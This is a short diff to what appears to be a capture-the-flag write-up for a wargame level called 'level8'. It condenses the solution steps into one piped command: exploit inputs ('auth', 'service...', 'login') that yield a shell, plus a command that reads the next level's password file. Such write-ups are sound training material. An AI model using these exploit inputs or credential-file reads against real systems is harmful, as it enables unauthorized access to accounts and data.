@@ -15,19 +15,7 @@
 ## TL;DR:
 
 ```bash
-./level8
-```
-
-Then inside the program:
-```bash
-auth whatever
-service0123456789abcdef
-login
-```
-
-Then inside the given shell:
-```bash
-cat /home/user/level9/.pass | head -n 1
+((printf 'auth whatever\nservice0123456789abcdef\nlogin\n'; cat) | ./level8) <<< 'cat /home/user/level9/.pass | head -n 1'
 ```
 
 <br>
